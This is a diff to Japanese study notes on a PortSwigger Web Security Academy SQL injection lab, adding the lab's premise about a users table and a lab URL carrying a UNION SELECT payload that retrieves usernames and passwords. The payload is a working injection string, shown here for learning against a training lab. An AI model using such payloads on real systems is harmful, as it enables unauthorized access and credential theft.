@@ -82,4 +82,6 @@ https://ac7a1f231e01348fc07611b30004008f.web-security-academy.net/filter?categor
 
 [lab](https://portswigger.net/web-security/sql-injection/union-attacks/lab-retrieve-data-from-other-tables)では、テーブル名とタプル名は前提条件として与えられている。
 
->
+> The database contains a different table called `users`, with columns called `username` and `password`.
+
+https://acbc1f071fd1f67bc0b0442b00690077.web-security-academy.net/filter?category=Gifts%27union+select+username,password+from+users--
